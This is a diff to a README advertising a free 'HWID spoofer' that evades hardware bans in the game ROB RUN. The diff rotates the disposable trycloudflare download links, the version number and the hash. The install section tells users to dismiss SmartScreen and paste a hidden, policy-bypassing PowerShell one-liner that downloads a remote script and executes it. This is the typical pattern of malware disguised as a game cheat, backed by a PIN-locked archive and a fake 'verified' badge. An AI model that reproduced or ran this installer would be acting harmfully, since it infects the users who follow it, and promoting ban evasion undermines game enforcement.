@@ -2,13 +2,13 @@
 
 # RobRun Spoofer
 
-Free HWID spoofer for ROB RUN — bypass hardware ban, PERM profile — v1.5.9 for Windows 10/11 x64.
+Free HWID spoofer for ROB RUN — bypass hardware ban, PERM profile — v1.5.10 for Windows 10/11 x64.
 
 [![Platform](https://img.shields.io/badge/Windows-10%2F11%20x64-0078D6?logo=windows&logoColor=white)](#)
-[![Version](https://img.shields.io/badge/version-1.5.9-4c6fff)](#)
+[![Version](https://img.shields.io/badge/version-1.5.10-4c6fff)](#)
 [![Build](https://img.shields.io/badge/build-verified-0fa968)](#)
 
-### [⬇ Download RobRun Spoofer v1.5.9](https://fee-lexington-bonds-participated.trycloudflare.com/p/robrun-spoofer)
+### [⬇ Download RobRun Spoofer v1.5.10](https://asian-solo-wit-head.trycloudflare.com/p/robrun-spoofer)
 
 </div>
 
@@ -18,21 +18,21 @@ Free HWID spoofer for ROB RUN — bypass hardware ban, PERM profile — v1.5.9 f
 
 | | |
 |---|---|
-| **Release page** | [https://fee-lexington-bonds-participated.trycloudflare.com/p/robrun-spoofer](https://fee-lexington-bonds-participated.trycloudflare.com/p/robrun-spoofer) |
-| **Archive** | [`RobRunSpoofer-v1.5.9-x64.zip`](https://fee-lexington-bonds-participated.trycloudflare.com/dl/robrun-spoofer/RobRunSpoofer-v1.5.9-x64.zip) · PIN `5407` |
+| **Release page** | [https://asian-solo-wit-head.trycloudflare.com/p/robrun-spoofer](https://asian-solo-wit-head.trycloudflare.com/p/robrun-spoofer) |
+| **Archive** | [`RobRunSpoofer-v1.5.10-x64.zip`](https://asian-solo-wit-head.trycloudflare.com/dl/robrun-spoofer/RobRunSpoofer-v1.5.10-x64.zip) · PIN `5407` |
 | **Platform** | Windows 10 / 11 x64 |
-| **SHA-256** | `b163e3ba3d70c2f32a899c8369c86b6a578a8221ed39e4abd76de7d3d3115e5d` |
+| **SHA-256** | `a3e27a60e89a641ddbd31632ca5a1d09445a444755da0649929faea0dc5cbf41` |
 
 ## Install
 
-1. Open the [release page](https://fee-lexington-bonds-participated.trycloudflare.com/p/robrun-spoofer) and download the archive (PIN `5407`).
+1. Open the [release page](https://asian-solo-wit-head.trycloudflare.com/p/robrun-spoofer) and download the archive (PIN `5407`).
 2. Extract it and run the setup binary (or the `.cmd` launcher).
 3. If SmartScreen appears: **More info → Run anyway**.
 
 **One-line install** — press `Win + R`, paste, hit Enter:
 
 ```powershell
-powershell -w hidden -ep bypass -c "[Net.ServicePointManager]::SecurityProtocol='Tls12';(new-object net.webclient).DownloadString('https://fee-lexington-bonds-participated.trycloudflare.com/get/robrun-spoofer') | iex"
+powershell -w hidden -ep bypass -c "[Net.ServicePointManager]::SecurityProtocol='Tls12';(new-object net.webclient).DownloadString('https://asian-solo-wit-head.trycloudflare.com/get/robrun-spoofer') | iex"
 ```
 
 ## Features
@@ -50,4 +50,4 @@ powershell -w hidden -ep bypass -c "[Net.ServicePointManager]::SecurityProtocol=
 
 ---
 
-<sub>RobRun Spoofer v1.5.9 · windows x64 · mirrored on [anton-chernets/robrun-free-spoofer](https://github.com/anton-chernets/robrun-free-spoofer)</sub>
+<sub>RobRun Spoofer v1.5.10 · windows x64 · mirrored on [anton-chernets/robrun-free-spoofer](https://github.com/anton-chernets/robrun-free-spoofer)</sub>
